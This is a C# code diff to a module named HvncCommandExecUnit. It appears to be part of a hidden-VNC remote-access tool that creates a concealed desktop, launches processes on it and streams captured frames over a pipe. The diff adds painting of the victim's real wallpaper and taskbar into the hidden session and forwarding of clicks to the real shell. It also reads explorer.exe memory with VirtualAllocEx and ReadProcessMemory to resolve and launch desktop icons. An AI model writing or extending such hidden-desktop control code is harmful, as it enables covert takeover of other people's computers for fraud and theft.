@@ -28,6 +28,15 @@ namespace HvncCommandExecUnit
         [DllImport("user32.dll", SetLastError = true)]
         public static extern IntPtr GetThreadDesktop(uint dwThreadId);
 
+        [DllImport("user32.dll", SetLastError = true)]
+        public static extern bool SwitchDesktop(IntPtr hDesktop);
+
+        [DllImport("user32.dll", SetLastError = true)]
+        public static extern IntPtr OpenInputDesktop(uint dwFlags, bool fInherit, uint dwDesiredAccess);
+
+        [DllImport("user32.dll")]
+        public static extern IntPtr GetShellWindow();
+
         [DllImport("kernel32.dll")]
         public static extern uint GetCurrentThreadId();
 
@@ -47,12 +56,40 @@ namespace HvncCommandExecUnit
         [DllImport("kernel32.dll")]
         public static extern bool TerminateProcess(IntPtr hProcess, uint uExitCode);
 
+        [DllImport("kernel32.dll", SetLastError = true)]
+        public static extern IntPtr VirtualAllocEx(IntPtr hProcess, IntPtr lpAddress, uint dwSize, uint flAllocationType, uint flProtect);
+
+        [DllImport("kernel32.dll")]
+        public static extern bool VirtualFreeEx(IntPtr hProcess, IntPtr lpAddress, uint dwSize, uint dwFreeType);
+
+        [DllImport("kernel32.dll")]
+        public static extern bool WriteProcessMemory(IntPtr hProcess, IntPtr lpBaseAddress, byte[] lpBuffer, uint nSize, out int lpNumberOfBytesWritten);
+
+        [DllImport("kernel32.dll")]
+        public static extern bool ReadProcessMemory(IntPtr hProcess, IntPtr lpBaseAddress, byte[] lpBuffer, uint nSize, out int lpNumberOfBytesRead);
+
+        public const uint PROCESS_VM_OPERATION = 0x0008;
+        public const uint PROCESS_VM_READ = 0x0010;
+        public const uint PROCESS_VM_WRITE = 0x0020;
+        public const uint MEM_COMMIT = 0x1000;
+        public const uint MEM_RELEASE = 0x8000;
+        public const uint PAGE_READWRITE = 0x04;
+
         // GDI / Screen
+        [DllImport("user32.dll", CharSet = CharSet.Unicode)]
+        public static extern IntPtr FindWindowW(string lpClassName, string lpWindowName);
+
+        [DllImport("user32.dll", CharSet = CharSet.Unicode)]
+        public static extern IntPtr FindWindowExW(IntPtr hWndParent, IntPtr hWndChildAfter, string lpszClass, string lpszWindow);
+
         [DllImport("user32.dll")]
         public static extern int GetSystemMetrics(int nIndex);
 
         [DllImport("user32.dll")]
         public static extern IntPtr GetDC(IntPtr hWnd);
+
+        [DllImport("user32.dll")]
+        public static extern IntPtr GetWindowDC(IntPtr hWnd);
 
         [DllImport("user32.dll")]
         public static extern int ReleaseDC(IntPtr hWnd, IntPtr hDC);
@@ -187,8 +224,24 @@ namespace HvncCommandExecUnit
         [DllImport("kernel32.dll")]
         public static extern void Sleep(uint dwMilliseconds);
 
+        // Registry
+        [DllImport("advapi32.dll", CharSet = CharSet.Unicode, SetLastError = true)]
+        public static extern int RegOpenKeyExW(IntPtr hKey, string subKey, uint options, int samDesired, out IntPtr phkResult);
+
+        [DllImport("advapi32.dll", CharSet = CharSet.Unicode, SetLastError = true)]
+        public static extern int RegQueryValueExW(IntPtr hKey, string valueName, IntPtr reserved, ref int type, ref int data, ref int dataSize);
+
+        [DllImport("advapi32.dll", CharSet = CharSet.Unicode, SetLastError = true)]
+        public static extern int RegSetValueExW(IntPtr hKey, string valueName, int reserved, int type, ref int data, int dataSize);
+
+        [DllImport("advapi32.dll", SetLastError = true)]
+        public static extern int RegCloseKey(IntPtr hKey);
+
+        public static readonly IntPtr HKEY_CURRENT_USER = new IntPtr(unchecked((int)0x80000001));
+
         // Constants
         public const uint GENERIC_ALL = 0x10000000;
+        public const uint DESKTOP_ALL_ACCESS = 0x01FF;
         public const uint PROCESS_TERMINATE = 0x0001;
         public const int SM_CXSCREEN = 0;
         public const int SM_CYSCREEN = 1;
@@ -247,6 +300,13 @@ namespace HvncCommandExecUnit
         public const int SC_MAXIMIZE = 0xF030;
         public const int SC_RESTORE = 0xF120;
         public const int SC_TASKLIST = 0xF130;
+
+        // ListView messages for desktop icon interaction
+        public const uint LVM_FIRST = 0x1000;
+        public const uint LVM_GETITEMCOUNT = LVM_FIRST + 4;
+        public const uint LVM_GETITEMPOSITION = LVM_FIRST + 16;
+        public const uint LVM_GETITEMW = LVM_FIRST + 75;
+        public const uint LVM_HITTEST = LVM_FIRST + 18;
 
         // Structures
         [StructLayout(LayoutKind.Sequential)]
@@ -349,6 +409,10 @@ namespace HvncCommandExecUnit
         public IntPtr HOrigDesktop;
         public string DesktopName;
         public uint ExplorerPid;
+        public IntPtr ProgmanHwnd;
+        public IntPtr TrayHwnd;
+        public IntPtr ShellDefViewHwnd;
+        public IntPtr DesktopListViewHwnd;
 
         public byte[] PrevPixels;
         public int PrevWidth, PrevHeight;
@@ -442,11 +506,21 @@ namespace HvncCommandExecUnit
         {
             session.HOrigDesktop = Native.GetThreadDesktop(Native.GetCurrentThreadId());
 
+            // Capture real desktop shell handles BEFORE switching
+            session.ProgmanHwnd = Native.FindWindowW("Progman", null);
+            session.TrayHwnd = Native.FindWindowW("Shell_TrayWnd", null);
+            if (session.ProgmanHwnd != IntPtr.Zero)
+            {
+                session.ShellDefViewHwnd = Native.FindWindowExW(session.ProgmanHwnd, IntPtr.Zero, "SHELLDLL_DefView", null);
+                if (session.ShellDefViewHwnd != IntPtr.Zero)
+                    session.DesktopListViewHwnd = Native.FindWindowExW(session.ShellDefViewHwnd, IntPtr.Zero, "SysListView32", null);
+            }
+
             string desktopName = "HVNC_" + new Random().Next(10000, 99999);
             session.DesktopName = desktopName;
 
             IntPtr hDesktop = Native.CreateDesktopW(desktopName, IntPtr.Zero, IntPtr.Zero, 0,
-                Native.GENERIC_ALL, IntPtr.Zero);
+                Native.DESKTOP_ALL_ACCESS, IntPtr.Zero);
             if (hDesktop == IntPtr.Zero)
                 throw new InvalidOperationException("Failed to create hidden desktop");
             session.HDesktop = hDesktop;
@@ -456,6 +530,7 @@ namespace HvncCommandExecUnit
             si.cb = (uint)Marshal.SizeOf(typeof(Native.STARTUPINFOW));
             si.lpDesktop = desktopName;
             Native.PROCESS_INFORMATION pi;
+
             if (Native.CreateProcessW(null, config.ProcessName, IntPtr.Zero, IntPtr.Zero,
                 false, 0, IntPtr.Zero, null, ref si, out pi))
             {
@@ -469,7 +544,7 @@ namespace HvncCommandExecUnit
             pipe.sendResult(Encoding.UTF8.GetBytes(statusJson));
 
             // Give the launched process time to initialize
-            Native.Sleep(3000);
+            Native.Sleep(5000);
             session.LastFullAt = Environment.TickCount;
 
             // Capture loop
@@ -526,22 +601,74 @@ namespace HvncCommandExecUnit
                     oldBitmap = Native.SelectObject(hMemDC, hBitmap);
                     if (oldBitmap == IntPtr.Zero) return null;
 
-                    // Black fill — the hidden desktop shell renders black
-                    Native.PatBlt(hMemDC, 0, 0, width, height, Native.BLACKNESS);
+                    // Paint real desktop background (Progman = wallpaper + icons)
+                    bool bgPainted = false;
+                    if (session.ProgmanHwnd != IntPtr.Zero)
+                    {
+                        Native.SetThreadDesktop(session.HOrigDesktop);
+                        IntPtr bgDC = Native.CreateCompatibleDC(hScreenDC);
+                        if (bgDC != IntPtr.Zero)
+                        {
+                            IntPtr bgBmp = Native.CreateCompatibleBitmap(hScreenDC, width, height);
+                            if (bgBmp != IntPtr.Zero)
+                            {
+                                IntPtr oldBg = Native.SelectObject(bgDC, bgBmp);
+                                if (Native.PrintWindow(session.ProgmanHwnd, bgDC, Native.PW_RENDERFULLCONTENT))
+                                {
+                                    Native.BitBlt(hMemDC, 0, 0, width, height, bgDC, 0, 0, Native.SRCCOPY);
+                                    bgPainted = true;
+                                }
+                                Native.SelectObject(bgDC, oldBg);
+                                Native.DeleteObject(bgBmp);
+                            }
+                            Native.DeleteDC(bgDC);
+                        }
+                        Native.SetThreadDesktop(session.HDesktop);
+                    }
+                    if (!bgPainted)
+                        Native.PatBlt(hMemDC, 0, 0, width, height, Native.BLACKNESS);
+
+                    // Paint real taskbar at bottom of frame
+                    if (session.TrayHwnd != IntPtr.Zero)
+                    {
+                        Native.SetThreadDesktop(session.HOrigDesktop);
+                        Native.RECT trayRect;
+                        Native.GetWindowRect(session.TrayHwnd, out trayRect);
+                        int tw = trayRect.Right - trayRect.Left;
+                        int th = trayRect.Bottom - trayRect.Top;
+                        if (tw > 0 && th > 0)
+                        {
+                            IntPtr tDC = Native.CreateCompatibleDC(hScreenDC);
+                            if (tDC != IntPtr.Zero)
+                            {
+                                IntPtr tBmp = Native.CreateCompatibleBitmap(hScreenDC, tw, th);
+                                if (tBmp != IntPtr.Zero)
+                                {
+                                    IntPtr oldT = Native.SelectObject(tDC, tBmp);
+                                    if (Native.PrintWindow(session.TrayHwnd, tDC, Native.PW_RENDERFULLCONTENT))
+                                        Native.BitBlt(hMemDC, 0, height - th, tw, th, tDC, 0, 0, Native.SRCCOPY);
+                                    Native.SelectObject(tDC, oldT);
+                                    Native.DeleteObject(tBmp);
+                                }
+                                Native.DeleteDC(tDC);
+                            }
+                        }
+                        Native.SetThreadDesktop(session.HDesktop);
+                    }
 
                     // Enumerate visible windows and paint them back-to-front
                     var windows = new List<KeyValuePair<IntPtr, Native.RECT>>();
+                    var menuWindows = new List<KeyValuePair<IntPtr, Native.RECT>>();
                     Native.EnumDesktopWindows(session.HDesktop, (hwnd, lp) =>
                     {
                         if (Native.IsWindowVisible(hwnd) && !Native.IsIconic(hwnd))
                         {
-                            // Skip desktop shell windows (Progman, WorkerW) — they draw black
-                            if (!IsDesktopShellWindow(hwnd))
-                            {
-                                Native.RECT rc;
-                                Native.GetWindowRect(hwnd, out rc);
+                            Native.RECT rc;
+                            Native.GetWindowRect(hwnd, out rc);
+                            if (IsMenuWindow(hwnd))
+                                menuWindows.Add(new KeyValuePair<IntPtr, Native.RECT>(hwnd, rc));
+                            else
                                 windows.Add(new KeyValuePair<IntPtr, Native.RECT>(hwnd, rc));
-                            }
                         }
                         return true;
                     }, IntPtr.Zero);
@@ -572,6 +699,22 @@ namespace HvncCommandExecUnit
                             Native.DeleteObject(wBmp);
                         }
                         Native.DeleteDC(wDC);
+                    }
+
+                    // Paint menu windows last (on top) using GetWindowDC like Clockwork
+                    for (int i = menuWindows.Count - 1; i >= 0; i--)
+                    {
+                        var w = menuWindows[i];
+                        int ww = w.Value.Right - w.Value.Left;
+                        int wh = w.Value.Bottom - w.Value.Top;
+                        if (ww <= 0 || wh <= 0) continue;
+                        IntPtr menuDC = Native.GetWindowDC(w.Key);
+                        if (menuDC != IntPtr.Zero)
+                        {
+                            Native.BitBlt(hMemDC, w.Value.Left, w.Value.Top, ww, wh,
+                                menuDC, 0, 0, Native.SRCCOPY);
+                            Native.ReleaseDC(w.Key, menuDC);
+                        }
                     }
 
                     // Extract pixels
@@ -802,7 +945,11 @@ namespace HvncCommandExecUnit
             }
 
             IntPtr topWnd = FindWindowAtPoint(session.HDesktop, x, y);
-            if (topWnd == IntPtr.Zero) return;
+            if (topWnd == IntPtr.Zero)
+            {
+                HandleDesktopClick(session, x, y, button, action);
+                return;
+            }
 
             bool isMenu = IsMenuWindow(topWnd);
             IntPtr targetWnd = isMenu ? topWnd : DeepestChild(topWnd, x, y);
@@ -946,6 +1093,215 @@ namespace HvncCommandExecUnit
             {
                 if (attached) Native.AttachThreadInput(myTid, targetTid, false);
             }
+        }
+
+        // ----------------------------------------------------------------
+        //  Desktop background click handler (icons, right-click, taskbar)
+        // ----------------------------------------------------------------
+        private static void HandleDesktopClick(HvncSession session, int x, int y, string button, string action)
+        {
+            int screenH = Native.GetSystemMetrics(Native.SM_CYSCREEN);
+            int screenW = Native.GetSystemMetrics(Native.SM_CXSCREEN);
+
+            // Click on taskbar area (bottom 48px) — forward to real taskbar
+            if (session.TrayHwnd != IntPtr.Zero)
+            {
+                Native.RECT trayRect;
+                Native.GetWindowRect(session.TrayHwnd, out trayRect);
+                int trayH = trayRect.Bottom - trayRect.Top;
+                if (y >= screenH - trayH)
+                {
+                    Native.SetThreadDesktop(session.HOrigDesktop);
+                    int trayX = x;
+                    int trayY = y - (screenH - trayH);
+                    var pt = new Native.POINT(trayX, trayY);
+                    IntPtr lp = MakeLParam(pt.X, pt.Y);
+                    if (button == "left")
+                    {
+                        Native.PostMessageW(session.TrayHwnd, Native.WM_LBUTTONDOWN, (IntPtr)Native.MK_LBUTTON, lp);
+                        Thread.Sleep(50);
+                        Native.PostMessageW(session.TrayHwnd, Native.WM_LBUTTONUP, IntPtr.Zero, lp);
+                    }
+                    else if (button == "right")
+                    {
+                        Native.PostMessageW(session.TrayHwnd, Native.WM_RBUTTONDOWN, (IntPtr)Native.MK_RBUTTON, lp);
+                        Thread.Sleep(50);
+                        Native.PostMessageW(session.TrayHwnd, Native.WM_RBUTTONUP, IntPtr.Zero, lp);
+                    }
+                    Native.SetThreadDesktop(session.HDesktop);
+                    return;
+                }
+            }
+
+            // Double-click on desktop icon → find which icon and launch it
+            if (action == "dblclick" && session.DesktopListViewHwnd != IntPtr.Zero)
+            {
+                string iconName = GetDesktopIconAt(session, x, y);
+                if (iconName != null)
+                {
+                    string path = ResolveDesktopIcon(iconName);
+                    if (path != null)
+                    {
+                        var si = new Native.STARTUPINFOW();
+                        si.cb = (uint)Marshal.SizeOf(typeof(Native.STARTUPINFOW));
+                        si.lpDesktop = session.DesktopName;
+                        Native.PROCESS_INFORMATION pi;
+                        string cmd = path.EndsWith(".lnk", StringComparison.OrdinalIgnoreCase)
+                            ? "cmd.exe /c start \"\" \"" + path + "\"" : path;
+                        Native.CreateProcessW(null, cmd, IntPtr.Zero, IntPtr.Zero,
+                            false, 0, IntPtr.Zero, null, ref si, out pi);
+                        if (pi.hProcess != IntPtr.Zero) Native.CloseHandle(pi.hProcess);
+                        if (pi.hThread != IntPtr.Zero) Native.CloseHandle(pi.hThread);
+                    }
+                    return;
+                }
+            }
+
+            // Right-click on desktop background → open context menu via SHELLDLL_DefView
+            if (button == "right" && session.ShellDefViewHwnd != IntPtr.Zero)
+            {
+                Native.SetThreadDesktop(session.HOrigDesktop);
+                IntPtr lp = MakeLParam(x, y);
+                Native.PostMessageW(session.ShellDefViewHwnd, Native.WM_RBUTTONDOWN, (IntPtr)Native.MK_RBUTTON, lp);
+                Thread.Sleep(50);
+                Native.PostMessageW(session.ShellDefViewHwnd, Native.WM_RBUTTONUP, IntPtr.Zero, lp);
+                Native.SetThreadDesktop(session.HDesktop);
+                return;
+            }
+
+            // Single click on desktop → try to select/deselect icon
+            if (button == "left" && session.DesktopListViewHwnd != IntPtr.Zero)
+            {
+                Native.SetThreadDesktop(session.HOrigDesktop);
+                var pt = new Native.POINT(x, y);
+                Native.ScreenToClient(session.DesktopListViewHwnd, ref pt);
+                IntPtr lp = MakeLParam(pt.X, pt.Y);
+                Native.PostMessageW(session.DesktopListViewHwnd, Native.WM_LBUTTONDOWN, (IntPtr)Native.MK_LBUTTON, lp);
+                Thread.Sleep(50);
+                Native.PostMessageW(session.DesktopListViewHwnd, Native.WM_LBUTTONUP, IntPtr.Zero, lp);
+                Native.SetThreadDesktop(session.HDesktop);
+            }
+        }
+
+        private static string GetDesktopIconAt(HvncSession session, int clickX, int clickY)
+        {
+            if (session.DesktopListViewHwnd == IntPtr.Zero) return null;
+
+            Native.SetThreadDesktop(session.HOrigDesktop);
+            try
+            {
+                int count = (int)Native.SendMessageW(session.DesktopListViewHwnd, Native.LVM_GETITEMCOUNT, IntPtr.Zero, IntPtr.Zero);
+                if (count <= 0) return null;
+
+                uint explorerPid;
+                Native.GetWindowThreadProcessId(session.DesktopListViewHwnd, out explorerPid);
+                if (explorerPid == 0) return null;
+
+                IntPtr hProc = Native.OpenProcess(
+                    Native.PROCESS_VM_OPERATION | Native.PROCESS_VM_READ | Native.PROCESS_VM_WRITE,
+                    false, explorerPid);
+                if (hProc == IntPtr.Zero) return null;
+
+                try
+                {
+                    IntPtr remoteMem = Native.VirtualAllocEx(hProc, IntPtr.Zero, 4096,
+                        Native.MEM_COMMIT, Native.PAGE_READWRITE);
+                    if (remoteMem == IntPtr.Zero) return null;
+
+                    try
+                    {
+                        int bestDist = int.MaxValue;
+                        int bestIdx = -1;
+
+                        for (int i = 0; i < count; i++)
+                        {
+                            Native.SendMessageW(session.DesktopListViewHwnd, Native.LVM_GETITEMPOSITION,
+                                (IntPtr)i, remoteMem);
+                            byte[] ptBuf = new byte[8];
+                            int bytesRead;
+                            Native.ReadProcessMemory(hProc, remoteMem, ptBuf, 8, out bytesRead);
+                            int ix = BitConverter.ToInt32(ptBuf, 0);
+                            int iy = BitConverter.ToInt32(ptBuf, 4);
+                            int dx = clickX - (ix + 36);
+                            int dy = clickY - (iy + 36);
+                            int dist = dx * dx + dy * dy;
+                            if (dist < bestDist && dist < 2500)
+                            {
+                                bestDist = dist;
+                                bestIdx = i;
+                            }
+                        }
+
+                        if (bestIdx < 0) return null;
+
+                        byte[] lvItem = new byte[60];
+                        IntPtr textBuf = (IntPtr)((long)remoteMem + 256);
+                        BitConverter.GetBytes(0x0001).CopyTo(lvItem, 0); // mask = LVIF_TEXT
+                        BitConverter.GetBytes(bestIdx).CopyTo(lvItem, 4); // iItem
+                        BitConverter.GetBytes(0).CopyTo(lvItem, 8); // iSubItem
+                        if (IntPtr.Size == 8)
+                        {
+                            BitConverter.GetBytes(textBuf.ToInt64()).CopyTo(lvItem, 24); // pszText (64-bit offset)
+                            BitConverter.GetBytes(260).CopyTo(lvItem, 32); // cchTextMax
+                        }
+                        else
+                        {
+                            BitConverter.GetBytes(textBuf.ToInt32()).CopyTo(lvItem, 20); // pszText (32-bit offset)
+                            BitConverter.GetBytes(260).CopyTo(lvItem, 24); // cchTextMax
+                        }
+
+                        int written;
+                        Native.WriteProcessMemory(hProc, remoteMem, lvItem, (uint)lvItem.Length, out written);
+                        Native.SendMessageW(session.DesktopListViewHwnd, Native.LVM_GETITEMW, IntPtr.Zero, remoteMem);
+
+                        byte[] nameBuf = new byte[520];
+                        int nameRead;
+                        Native.ReadProcessMemory(hProc, textBuf, nameBuf, 520, out nameRead);
+
+                        string name = Encoding.Unicode.GetString(nameBuf);
+                        int nullIdx = name.IndexOf('\0');
+                        if (nullIdx >= 0) name = name.Substring(0, nullIdx);
+                        return name.Length > 0 ? name : null;
+                    }
+                    finally
+                    {
+                        Native.VirtualFreeEx(hProc, remoteMem, 0, Native.MEM_RELEASE);
+                    }
+                }
+                finally
+                {
+                    Native.CloseHandle(hProc);
+                }
+            }
+            finally
+            {
+                Native.SetThreadDesktop(session.HDesktop);
+            }
+        }
+
+        private static string ResolveDesktopIcon(string iconName)
+        {
+            string userDesktop = Environment.GetFolderPath(Environment.SpecialFolder.DesktopDirectory);
+            string publicDesktop = Environment.GetEnvironmentVariable("PUBLIC");
+            if (publicDesktop != null) publicDesktop = System.IO.Path.Combine(publicDesktop, "Desktop");
+
+            string[] extensions = { "", ".lnk", ".url", ".exe" };
+            string[] folders = publicDesktop != null
+                ? new[] { userDesktop, publicDesktop }
+                : new[] { userDesktop };
+
+            foreach (string folder in folders)
+            {
+                foreach (string ext in extensions)
+                {
+                    string path = System.IO.Path.Combine(folder, iconName + ext);
+                    if (System.IO.File.Exists(path)) return path;
+                }
+                string dirPath = System.IO.Path.Combine(folder, iconName);
+                if (System.IO.Directory.Exists(dirPath))
+                    return "explorer.exe /e," + dirPath;
+            }
+            return null;
         }
 
         // ----------------------------------------------------------------
